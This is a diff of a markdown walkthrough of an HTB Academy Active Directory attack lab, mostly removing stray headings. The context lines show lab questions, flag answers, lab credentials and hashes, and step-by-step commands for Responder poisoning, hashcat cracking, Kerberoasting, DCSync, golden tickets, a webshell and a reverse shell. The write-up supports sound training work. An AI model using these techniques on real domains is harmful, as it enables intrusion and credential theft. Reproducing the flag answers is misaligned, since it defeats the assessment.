@@ -85,9 +85,6 @@ Method: we will search on google the string:
 'HTB{**}', by necessarily the substring 'intext:"HTB{' will appear.
 
 
-
-### Lets search
-
 So we search that string within the url 'inlanefreight.com' (its google patterned
 search).
 Lets search:
@@ -110,7 +107,6 @@ this result was here. But that was not the answer. *
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p002_03.png)
 *_Figure 2.3 — Lab execution and output verification (Page 2)_*
-
 
 
 ### Initial Enumeration of the Domain
@@ -148,9 +144,6 @@ and here:
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
 
 
-
-### First command
-
 > **Lab Question (Page 4)**: What host is running "Microsoft SQL Server 2019 15.00.2000.00"? (IP address, not Resolved name)
 >
 > **Flag / Answer**: `172.16.5.130`
@@ -181,9 +174,6 @@ Now that we have that, we can run the 'fping':
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
 
 
-
-### We will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -203,7 +193,6 @@ alive_host.txt, and filter the results for the 4 lines relevant to the string
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p005_03.jpg)
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
-
 
 
 ### LLMNR/NBT-NS Poisoning - from Linux
@@ -236,9 +225,6 @@ Request packets is being captured and fake response are being sent:
 *_Figure 6.1 — Lab execution and output verification (Page 6)_*
 
 
-
-### After a while
-
 > **Lab Question (Page 7)**: [SMB] NTLMv2-SSP Hash: backupagent::INLANEFREIGHT:8303f5af0f4a7186:D227F8678FD5415C BD0351E4B60D8788:0101000000000000005797B8CDC7DA018AC49B9E96B 7E4270000000002000800420054004B00440001001E00570049004E002D0 044004D00500051005400330051004600340052004100040034005700490 04E002D0044004D005000510054003300510046003400520041002E00420 054004B0044002E004C004F00430041004C0003001400420054004B00440 02E004C004F00430041004C0005001400420054004B0044002E004C004F0 0430041004C0007000800005797B8CDC7DA0106000400020000000800300 0300000000000000000000000003000000E7AC24EAEDFD6B815AACF9223A 6A5F985235F3D4C8538B5A6B6CF1941DBA52F0A001000000000000000000 000000000000000000900220063006900660073002F003100370032002E0 0310036002E0035002E003200320035000000000000000000
 >
 > **Flag / Answer**: `Completed / Verified`
@@ -250,9 +236,6 @@ Request packets is being captured and fake response are being sent:
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p007_02.jpg)
 *_Figure 7.2 — Lab execution and output verification (Page 7)_*
 
-
-
-### 'hash_backupagent' (along with the username and domain)
 
 > **Lab Question (Page 8)**: Crack the hash for the previous account and submit the cleartext password as your answer.
 >
@@ -280,9 +263,6 @@ after some metadata presentation, it will crack the hash and display the result:
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p008_02.jpg)
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
-
-
-### 'wley' hash
 
 > **Lab Question (Page 9)**: Run Responder and obtain an NTLMv2 hash for the user wley. Crack the hash using Hashcat and submit the user's password as your answer.
 >
@@ -319,7 +299,6 @@ hashcat -m 5600 hash_wley.txt rockyou.txt
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p009_02.jpg)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
-
 
 
 ### LLMNR/NBT-NS Poisoning - from Windows
@@ -364,9 +343,6 @@ the console*
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
 
-
-### the windows instance)
-
 The program captured 'svc_qualys' hash, and stored it in Inveigh-NTLMv2.txt:
 
 svc_qualys::INLANEFREIGHT:875DBED6FA2105CD:E77DD9A52B6D70BEFDA72BAD5
@@ -398,7 +374,6 @@ hashcat -m 5600 hash_svc_qualys.txt rockyou.txt
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p011_02.jpg)
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
-
 
 
 ### Enumerating & Retrieving Password Policies
@@ -434,9 +409,6 @@ First we will use 'nmap -sV' to confirm the target system is of Windows OS:
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p012_03.jpg)
 *_Figure 12.3 — Lab execution and output verification (Page 12)_*
 
-
-
-### And it is! Now let's proceed – we now run the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -477,7 +449,6 @@ avazquez:Password123 in this case. We run it:
 *_Figure 13.4 — Lab execution and output verification (Page 13)_*
 
 
-
 ### Password Spraying - Making a Target User List
 
 > **Lab Question (Page 14)**: Enumerate valid usernames using Kerbrute and the wordlist located at /opt/jsmith.txt on the ATTACK01 host. How many valid usernames can we enumerate with just this wordlist from an unauthenticated standpoint?
@@ -501,7 +472,6 @@ presented.
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p014_01.jpg)
 *_Figure 14.1 — Lab execution and output verification (Page 14)_*
-
 
 
 ### Internal Password Spraying - from Linux
@@ -542,7 +512,6 @@ There are 3 results, we simply take the one which begins with 's'
 *_Figure 15.2 — Lab execution and output verification (Page 15)_*
 
 
-
 ### Internal Password Spraying - from Windows
 
 > **Lab Question (Page 16)**: Using the examples shown in this section, find a user with the password Winter2022. Submit the username as the answer.
@@ -580,7 +549,6 @@ the execution found the user 'dbranch' with the password 'Winter2022'.
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p016_03.jpg)
 *_Figure 16.3 — Lab execution and output verification (Page 16)_*
-
 
 
 ### Credentialed Enumeration - from Linux
@@ -630,7 +598,6 @@ groups data. Then we will filter for 'Interns' group to be displayed:
 *_Figure 17.3 — Lab execution and output verification (Page 17)_*
 
 
-
 ### Credentialed Enumeration - from Windows
 
 > **Lab Question (Page 18)**: Using Bloodhound, determine how many Kerberoastable accounts exist within the INLANEFREIGHT domain. (Submit the number as the answer)
@@ -670,9 +637,6 @@ Open it, the default credentials will be automatically processed
 *_Figure 18.3 — Lab execution and output verification (Page 18)_*
 
 
-
-### And we will get to the main dashboard screen
-
 (however for emergency the credentials are neo4j:HTB_@cademy_stdnt!),
 And we will get to the main dashboard screen:
 
@@ -700,9 +664,6 @@ of an SPN allows the Kerberos service ticket to be requested.
 *_Figure 19.3 — Lab execution and output verification (Page 19)_*
 
 
-
-### And select: 'INLANEFREIGHT.LOCAL'
-
 Another method would be to search on the filter 'domain:'
 And select: 'INLANEFREIGHT.LOCAL':
 
@@ -725,9 +686,6 @@ of 'Bloodhound' graphical interface *
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p020_03.jpg)
 *_Figure 20.3 — Lab execution and output verification (Page 20)_*
 
-
-
-### And during execution this xml string will appear
 
 > **Lab Question (Page 21)**: What PowerView function allows us to test if a user has administrative access to a local or remote host?
 >
@@ -762,7 +720,6 @@ encountering further explanation *
 *_Figure 21.3 — Lab execution and output verification (Page 21)_*
 
 
-
 ### Living Off the Land
 
 > **Lab Question (Page 22)**: Enumerate the host's security configuration information and provide its AMProductVersion.
@@ -794,9 +751,6 @@ And we select the non-trivial name
 *_Figure 22.2 — Lab execution and output verification (Page 22)_*
 
 
-
-### (disabled), then we output the attribute 'Description'
-
 > **Lab Question (Page 23)**: Utilizing techniques learned in this section, find the flag hidden in the description field of a disabled account with administrative privileges. Submit the flag as the answer.
 >
 > **Flag / Answer**: `HTB{LD@P_I$_W1ld}`
@@ -818,7 +772,6 @@ it was not built with direct accordance of the section instructions *
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p023_01.jpg)
 *_Figure 23.1 — Lab execution and output verification (Page 23)_*
-
 
 
 ### Kerberoasting - from Linux
@@ -856,9 +809,6 @@ machine.
 *_Figure 24.1 — Lab execution and output verification (Page 24)_*
 
 
-
-### The next stage is running hashcat on sapservice_tgs.txt
-
 > **Lab Question (Page 25)**: What powerful local group on the Domain Controller is the SAPService user a member of?
 >
 > **Flag / Answer**: `Account Operators`
@@ -881,9 +831,6 @@ a bit explanation on the parameters:
 *_Figure 25.2 — Lab execution and output verification (Page 25)_*
 
 
-
-### distinguished names of the groups, lets run it
-
 The most relevant parameter in our case is the 'dn' – which returns
 distinguished names of the groups, lets run it:
 
@@ -896,7 +843,6 @@ results display).
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p026_02.jpg)
 *_Figure 26.2 — Lab execution and output verification (Page 26)_*
-
 
 
 ### Kerberoasting - from Windows
@@ -918,7 +864,7 @@ $spn = "vmware/inlanefreight.local"
 $serviceAccount = Get-DomainObject -LDAPFilter
 "(servicePrincipalName=$spn)"
 
-# Output the service account details
+\# Output the service account details
 $serviceAccount | select samAccountName
 In this script we are checking what is the service account is associated with the
 SPN 'vmware/inlanefreight.local'.
@@ -942,9 +888,6 @@ $hash | Out-File -FilePath $outputFile
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p027_01.jpg)
 *_Figure 27.1 — Lab execution and output verification (Page 27)_*
 
-
-
-### The key command in the script above is
 
 We are doing here the process we did with GetUserSPNs in Linux-Kerberoasting
 section.
@@ -977,7 +920,6 @@ here (or the correct linux 'sed' or 'tr' commands) and the proceed from here. *
 *_Figure 28.3 — Lab execution and output verification (Page 28)_*
 
 
-
 ### Access Control List (ACL) Abuse Primer
 
 > **Lab Question (Page 29)**: What type of ACL defines which security principals are granted or denied access to an object? (one word)
@@ -996,7 +938,6 @@ Answer: GenericAll
 Method: "GenericAll - this grants us full control over a target object. Again, depending
 on if this is granted over a user or group, we could modify group membership, force
 change a password, or perform a targeted Kerberoasting attack."
-
 
 
 ### ACL Enumeration
@@ -1038,9 +979,6 @@ In this command we inspect the ACE guid we obtained:
 *_Figure 30.1 — Lab execution and output verification (Page 30)_*
 
 
-
-### 'ResolveGUIDs' flag
-
 > **Lab Question (Page 31)**: What flag can we use with PowerView to show us the ObjectAceType in a human-readable format during our enumeration?
 >
 > **Flag / Answer**: `ResolveGUIDs`
@@ -1065,9 +1003,6 @@ And the 'ObejectAceType' format is human-readable:
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p031_02.jpg)
 *_Figure 31.2 — Lab execution and output verification (Page 31)_*
 
-
-
-### to any non-protected attribute on an object
 
 > **Lab Question (Page 32)**: What privileges does the user damundsen have over the Help Desk Level 1 group?
 >
@@ -1102,9 +1037,6 @@ module.'
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p032_01.jpg)
 *_Figure 32.1 — Lab execution and output verification (Page 32)_*
 
-
-
-### And look for the property 'ActiveDirectoryRights'
 
 > **Lab Question (Page 33)**: Using the skills learned in this section, enumerate the ActiveDirectoryRights that the user forend has over the user dpayne (Dagmar Payne).
 >
@@ -1141,25 +1073,25 @@ Import-Module .\PowerView.ps1
 Step 1: Convert the user 'forend' to their SID
 $forendSid = Convert-NameToSid "forend"
 
-# Step 2: Convert the 'GPO Management' group to its
+\# Step 2: Convert the 'GPO Management' group to its
 distinguished name
 $gpoManagement = Get-DomainGroup -Identity "GPO Management"
 | Select-Object -ExpandProperty DistinguishedName
 
-# Step 3: Get the ACLs for the 'GPO Management' group
+\# Step 3: Get the ACLs for the 'GPO Management' group
 $acls = Get-DomainObjectACL -Identity $gpoManagement -
 ResolveGUIDs
 
-# Step 4: Filter the ACLs to find the ones that the 'forend'
+\# Step 4: Filter the ACLs to find the ones that the 'forend'
 user has
 $forendAcls = $acls | Where-Object { $_.SecurityIdentifier -
 eq $forendSid }
 
-# Step 5: Identify the ObjectAceType of the first right
+\# Step 5: Identify the ObjectAceType of the first right
 $firstRight = $forendAcls | Select-Object -First 1
 $objectAceType = $firstRight.ObjectAceType
 
-# Step 6: Output the ObjectAceType
+\# Step 6: Output the ObjectAceType
 ```bash
 echo $objectAceType
 ```
@@ -1169,7 +1101,6 @@ those which apply for 'forend' user – and return from the result the
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p034_01.jpg)
 *_Figure 34.1 — Lab execution and output verification (Page 34)_*
-
 
 
 ### ACL Abuse Tactics
@@ -1216,9 +1147,6 @@ established that 'wley' is authorized to do so in previous sections.
 *_Figure 35.1 — Lab execution and output verification (Page 35)_*
 
 
-
-### Level 1'. We will use the commands
-
 The next stage is to use 'damundsen' user (which we just got access to as we
 reset his password) to add him to the group 'Help Desk Level 1' (we already
 established in the previous 'damundsen' has genericWrite right over 'Help Desk
@@ -1259,9 +1187,6 @@ memberof
 *_Figure 36.2 — Lab execution and output verification (Page 36)_*
 
 
-
-### Also – with running this
-
 #### Technical Methodology & Exploit Execution:
 
 We can observe that members of 'Information Technology' have 'genericWrite'
@@ -1281,9 +1206,6 @@ Set-DomainObject -Credential $Cred2 -Identity adunn -SET
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p037_02.jpg)
 *_Figure 37.2 — Lab execution and output verification (Page 37)_*
 
-
-
-### Windows' section
 
 It worked. Now lets proceed with the kerberoasting attack.
 We will use the same commands sequence we used for 'Kerberoasting –
@@ -1324,7 +1246,6 @@ here):
 *_Figure 38.4 — Lab execution and output verification (Page 38)_*
 
 
-
 ### DCSync
 
 > **Lab Question (Page 39)**: Perform a DCSync attack and look for another user with the option "Store password using reversible encryption" set. Submit the username as your answer.
@@ -1360,9 +1281,6 @@ samaccountname,useraccountcontrol
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p039_01.jpg)
 *_Figure 39.1 — Lab execution and output verification (Page 39)_*
 
-
-
-### We will run the sequence of commands
 
 > **Lab Question (Page 40)**: What is this user's cleartext password?
 >
@@ -1400,9 +1318,6 @@ However personally I prefer the first method as it doesn't floods the terminal. 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p040_02.jpg)
 *_Figure 40.2 — Lab execution and output verification (Page 40)_*
 
-
-
-### Windows target machine
 
 > **Lab Question (Page 41)**: Perform a DCSync attack and submit the NTLM hash for the khartsfield user as your answer.
 >
@@ -1442,9 +1357,6 @@ data, on the target domain 'INLANEFREIGHT.LOCAL' and the target user
 *_Figure 41.3 — Lab execution and output verification (Page 41)_*
 
 
-
-### and we have the result
-
 and we have the result:
 
 * The entire section (DCSync) works because it already established that 'adunn'
@@ -1479,7 +1391,6 @@ order to retrieve the sensitive data there. *
 
 ![Figure 42.4 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p042_04.png)
 *_Figure 42.4 — Lab execution and output verification (Page 42)_*
-
 
 
 ### Privileged Access
@@ -1547,9 +1458,6 @@ We do have a possible connection.
 *_Figure 44.2 — Lab execution and output verification (Page 44)_*
 
 
-
-### Next, we will switch to the Linux 'ATTACK-01' machine
-
 #### Technical Methodology & Exploit Execution:
 
 mssqlclient.py INLANEFREIGHT/DAMUNDSEN@172.16.5.150 -
@@ -1579,7 +1487,6 @@ will enable it. *
 
 ![Figure 45.3 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p045_03.jpg)
 *_Figure 45.3 — Lab execution and output verification (Page 45)_*
-
 
 
 ### Bleeding Edge Vulnerabilities
@@ -1629,9 +1536,6 @@ The combination of the 2 vulnerabilities allows an attacker to change the
 *_Figure 46.1 — Lab execution and output verification (Page 46)_*
 
 
-
-### When running the command – the exploit will be executed
-
 #### Technical Methodology & Exploit Execution:
 
 type C:\Users\Administrator\Desktop\DailyTasks\flag.txt
@@ -1645,9 +1549,6 @@ type C:\Users\Administrator\Desktop\DailyTasks\flag.txt
 ![Figure 47.3 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p047_03.jpg)
 *_Figure 47.3 — Lab execution and output verification (Page 47)_*
 
-
-
-### For the payload – we will run the following command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1680,9 +1581,6 @@ Then move/copy the payload 'backupscript.dll' to the 'shared_folder':
 *_Figure 48.3 — Lab execution and output verification (Page 48)_*
 
 
-
-### show options to confirm
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1702,9 +1600,6 @@ machine. *
 *_Figure 49.2 — Lab execution and output verification (Page 49)_*
 
 
-
-### And when we run – we open the Metasploit terminal
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1719,7 +1614,6 @@ cat C:/Users/Administrator/Desktop/DailyTasks/flag.txt
 
 ![Figure 50.3 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p050_03.jpg)
 *_Figure 50.3 — Lab execution and output verification (Page 50)_*
-
 
 
 ### Miscellaneous Misconfigurations
@@ -1763,9 +1657,6 @@ Granting Ticket (TGT), set with the flag 'PreauthNotRequired':
 *_Figure 51.2 — Lab execution and output verification (Page 51)_*
 
 
-
-### 'ygroce'
-
 On the module they used the account of 'mmorgan' – so we proceed with
 'ygroce':
 .\Rubeus.exe asreproast /user:ygroce /nowrap /format:hashcat
@@ -1788,7 +1679,6 @@ hash, and '-m 18200' is the hashcat mode for AS-REP roasting attack:
 
 ![Figure 52.2 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p052_02.jpg)
 *_Figure 52.2 — Lab execution and output verification (Page 52)_*
-
 
 
 ### Domain Trusts Primer
@@ -1825,9 +1715,6 @@ child domain
 ![Figure 53.2 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p053_02.jpg)
 *_Figure 53.2 — Lab execution and output verification (Page 53)_*
 
-
-
-### And observe the results
 
 > **Lab Question (Page 54)**: What domain does the INLANEFREIGHT.LOCAL domain have a forest transitive trust with?
 >
@@ -1873,9 +1760,6 @@ if we have 'domainA', and child Domain of 'childA.domainA'. and we have
 *_Figure 54.3 — Lab execution and output verification (Page 54)_*
 
 
-
-### This time we look for the 'Direction' property
-
 > **Lab Question (Page 55)**: What direction is this trust?
 >
 > **Flag / Answer**: `BiDirectional`
@@ -1894,9 +1778,6 @@ This time we look for the 'Direction' property:
 ![Figure 55.1 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p055_01.jpg)
 *_Figure 55.1 — Lab execution and output verification (Page 55)_*
 
-
-
-### So all we have to do is to get its 'SID' with the command
 
 > **Lab Question (Page 56)**: What is the SID of the child domain?
 >
@@ -1942,9 +1823,6 @@ Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity
 *_Figure 56.3 — Lab execution and output verification (Page 56)_*
 
 
-
-### ADMINISTRATOR, and run the following command
-
 > **Lab Question (Page 57)**: Perform the ExtraSids attack to compromise the parent domain. Submit the contents of the flag.txt file located in the c:\ExtraSids folder on the ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL domain controller in the parent domain.
 >
 > **Flag / Answer**: `f@ll1ng_l1k3_d0m1no3$`
@@ -1977,9 +1855,6 @@ domain controllers:
 *_Figure 57.2 — Lab execution and output verification (Page 57)_*
 
 
-
-### Now, lets try to list DC01 file system with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1991,10 +1866,10 @@ As expected, – our access denied as we didn't exploit anything to get to DC01
 yet.
 So, we will use 'Rubeus' to create 'golden ticket' using the following command
 and the following parameters we had obtained so far:
-.\Rubeus.exe golden /rc4:<child domain's krbtgt NTLM hash>
-/domain:<child domain with the obtained FQDN> /sid:<child
-domain's SID>  /sids:<Enterprise Admins group SID>
-/user:<our custom username> /ptt
+.\Rubeus.exe golden /rc4:&lt;child domain's krbtgt NTLM hash>
+/domain:&lt;child domain with the obtained FQDN> /sid:<child
+domain's SID>  /sids:&lt;Enterprise Admins group SID>
+/user:&lt;our custom username> /ptt
 Let's enter the values:
 .\Rubeus.exe golden /rc4:9d765b482771505cbe97411065964d5f
 /domain:LOGISTICS.INLANEFREIGHT.LOCAL /sid:S-1-5-21-
@@ -2037,9 +1912,6 @@ domain due to the afro mentioned trust.
 *_Figure 59.4 — Lab execution and output verification (Page 59)_*
 
 
-
-### again
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2053,9 +1925,6 @@ $/ExtraSids/flag.txt
 ![Figure 60.2 — Lab execution and output verification (Page 60)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p060_02.jpg)
 *_Figure 60.2 — Lab execution and output verification (Page 60)_*
 
-
-
-### target IP is the DC02 IP
 
 > **Lab Question (Page 61)**: Perform the ExtraSids attack to compromise the parent domain from the Linux attack host. After compromising the parent domain obtain the NTLM hash for the Domain Admin user bross. Submit this hash as your answer.
 >
@@ -2095,9 +1964,6 @@ using lookupsid.py tool and then enter the same password:
 *_Figure 61.1 — Lab execution and output verification (Page 61)_*
 
 
-
-### will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 secretsdump.py logistics.inlanefreight.local/htb-
@@ -2120,14 +1986,11 @@ student_adm@172.16.5.5 | grep -B12 "Enterprise Admins"
 *_Figure 62.2 — Lab execution and output verification (Page 62)_*
 
 
-
-### machine and not the '172.16.5.240' – the DC02 machine. *
-
 #### Technical Methodology & Exploit Execution:
 
-ticketer.py -nthash <krbtgt NTLM hash> -domain <FQDN of
-child domain>.INLANEFREIGHT.LOCAL -domain-sid <SID of child
-domain> -extra-sid <SID of Enterprise Admins in parents
+ticketer.py -nthash &lt;krbtgt NTLM hash> -domain &lt;FQDN of
+child domain>.INLANEFREIGHT.LOCAL -domain-sid &lt;SID of child
+domain> -extra-sid &lt;SID of Enterprise Admins in parents
 domain> jonsnow
 place the values:
 ticketer.py -nthash 9d765b482771505cbe97411065964d5f -domain
@@ -2141,9 +2004,6 @@ LOGISTICS.INLANEFREIGHT.LOCAL -domain-sid S-1-5-21-
 ![Figure 63.2 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p063_02.jpg)
 *_Figure 63.2 — Lab execution and output verification (Page 63)_*
 
-
-
-### then – we can get 'bross' NTLM hash with this command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2166,9 +2026,6 @@ user 'jonsnow' in the parent domain:
 ![Figure 64.3 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p064_03.jpg)
 *_Figure 64.3 — Lab execution and output verification (Page 64)_*
 
-
-
-### Let's first determine our domain with the command
 
 > **Lab Question (Page 65)**: Perform a cross-forest Kerberoast attack and obtain the TGS for the mssqlsvc user. Crack the ticket and submit the account's cleartext password as your answer.
 >
@@ -2209,9 +2066,6 @@ susceptible for kerberoasting attack:
 *_Figure 65.1 — Lab execution and output verification (Page 65)_*
 
 
-
-### exploitation of the TGS – we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 Get-DomainUser -Domain FREIGHTLOGISTICS.LOCAL -Identity
@@ -2241,9 +2095,6 @@ exploitation of the TGS – we will use the command:
 *_Figure 66.4 — Lab execution and output verification (Page 66)_*
 
 
-
-### We use the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2256,9 +2107,6 @@ kerberoasting hash cracking. *:
 ![Figure 67.1 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p067_01.jpg)
 *_Figure 67.1 — Lab execution and output verification (Page 67)_*
 
-
-
-### we will use the credentials 'wley:transporter@4'
 
 > **Lab Question (Page 68)**: Kerberoast across the forest trust from the Linux attack host. Submit the name of another account with an SPN aside from MSSQLsvc.
 >
@@ -2284,9 +2132,6 @@ registered to him.
 ![Figure 68.1 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p068_01.jpg)
 *_Figure 68.1 — Lab execution and output verification (Page 68)_*
 
-
-
-### Once we have the tgs hash – time to hashcat
 
 > **Lab Question (Page 69)**: Crack the TGS and submit the cleartext password as your answer.
 >
@@ -2316,9 +2161,6 @@ all spaces and new lines before putting them within the target 'sapsso.txt' file
 ![Figure 69.2 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p069_02.jpg)
 *_Figure 69.2 — Lab execution and output verification (Page 69)_*
 
-
-
-### We will use the command
 
 > **Lab Question (Page 70)**: Log in to the ACADEMY-EA-DC03.FREIGHTLOGISTICS.LOCAL Domain Controller using the Domain Admin account password submitted for question #2 and submit the contents of the flag.txt file on the Administrator desktop.
 >
@@ -2356,9 +2198,6 @@ Here the obtained credentials 'sapsso:pabloPICASSO' will come in:
 *_Figure 70.3 — Lab execution and output verification (Page 70)_*
 
 
-
-### We will take the share 'C$' – the command will be
-
 #### Technical Methodology & Exploit Execution:
 
 get Users\Administrator\Desktop\flag.txt flag.txt
@@ -2389,7 +2228,6 @@ within FREIGHTLOGISTICS.LOCAL with compromised INLANEFREIGHT.LOCAL.
 *_Figure 71.4 — Lab execution and output verification (Page 71)_*
 
 
-
 ### Additional AD Auditing Techniques
 
 > **Lab Question (Page 72)**: Take some time to experiment with the tools from this section with the spawned target. When done, enter COMPLETE as the answer to this question.
@@ -2415,9 +2253,6 @@ Lets observe the output:
 *_Figure 72.2 — Lab execution and output verification (Page 72)_*
 
 
-
-### And open it
-
 #### Technical Methodology & Exploit Execution:
 
 .\PingCastle.exe
@@ -2437,9 +2272,6 @@ Lets run health check
 ![Figure 73.4 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p073_04.jpg)
 *_Figure 73.4 — Lab execution and output verification (Page 73)_*
 
-
-
-### And open the report
 
 ```bash
 Run and default domain 'INLANEFREIGHT.LOCAL'.
@@ -2479,7 +2311,6 @@ And start to investigate
 *_Figure 75.4 — Lab execution and output verification (Page 75)_*
 
 
-
 ### Capstone: Skills Assessment
 
 > **Lab Question (Page 76)**: Submit the contents of the flag.txt file on the administrator Desktop of the web server
@@ -2510,9 +2341,6 @@ Anyway lets go in to the web server on the '/uploads' path on the browser:
 ![Figure 76.2 — Lab execution and output verification (Page 76)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p076_02.jpg)
 *_Figure 76.2 — Lab execution and output verification (Page 76)_*
 
-
-
-### Lets select the former and enter to 'antak.aspx'
 
 We have 2 possible paths – 'antak.aspx' and 'web.config'.
 Lets select the former and enter to 'antak.aspx':
@@ -2551,9 +2379,6 @@ And run →
 *_Figure 77.6 — Lab execution and output verification (Page 77)_*
 
 
-
-### working directory
-
 > **Lab Question (Page 78)**: Kerberoast an account with the SPN MSSQLSvc/SQL01.inlanefreight.local:1433 and submit the account name as your answer
 >
 > **Flag / Answer**: `svc_sql`
@@ -2585,9 +2410,6 @@ Luckily the webshell provides us the means to upload files from our pwnbox
 *_Figure 78.3 — Lab execution and output verification (Page 78)_*
 
 
-
-### path ('~')
-
 So, the method will be a. get 'PowerView.ps1' on the pwnbox. b. upload it to
 the webshell via the upload option. c. bring it to the pwd path we seen 'C:\
 windows\system32\inetsrv' for convenience of use.
@@ -2613,9 +2435,6 @@ For that we first select 'Browse…' to select file:
 *_Figure 79.3 — Lab execution and output verification (Page 79)_*
 
 
-
-### Upload the file via selecting 'Upload the File'
-
 #### Technical Methodology & Exploit Execution:
 
 Move-Item -Path "C:\PowerView.ps1" -Destination
@@ -2639,9 +2458,6 @@ dir | findstr PowerView.ps1
 ![Figure 80.5 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p080_05.png)
 *_Figure 80.5 — Lab execution and output verification (Page 80)_*
 
-
-
-### I chose the listener-port to be 4447 arbitrary
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2668,9 +2484,6 @@ network (172.16.6.X), and the other to connect with the pwnbox.
 ![Figure 81.3 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p081_03.jpg)
 *_Figure 81.3 — Lab execution and output verification (Page 81)_*
 
-
-
-### While listening – on the web-shell enter the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2711,9 +2524,6 @@ is.
 *_Figure 82.3 — Lab execution and output verification (Page 82)_*
 
 
-
-### brought to this machine
-
 *Now – as it is PowerShell – the commands we run in here will be sea-blue as
 ```bash
 PowerShell commands despite the terminal window being dark-blue.
@@ -2738,9 +2548,6 @@ brought to this machine:
 ![Figure 83.1 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p083_01.jpg)
 *_Figure 83.1 — Lab execution and output verification (Page 83)_*
 
-
-
-### proceed to run the following commands on the reverse shell
 
 > **Lab Question (Page 84)**: Crack the account's password. Submit the cleartext value.
 >
@@ -2779,9 +2586,6 @@ hashcat -m 13100 svc_sql.txt rockyou.txt
 ![Figure 84.2 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p084_02.jpg)
 *_Figure 84.2 — Lab execution and output verification (Page 84)_*
 
-
-
-### to send a single ICMP request packet to the target host
 
 > **Lab Question (Page 85)**: Submit the contents of the flag.txt file on the Administrator desktop on MS01
 >
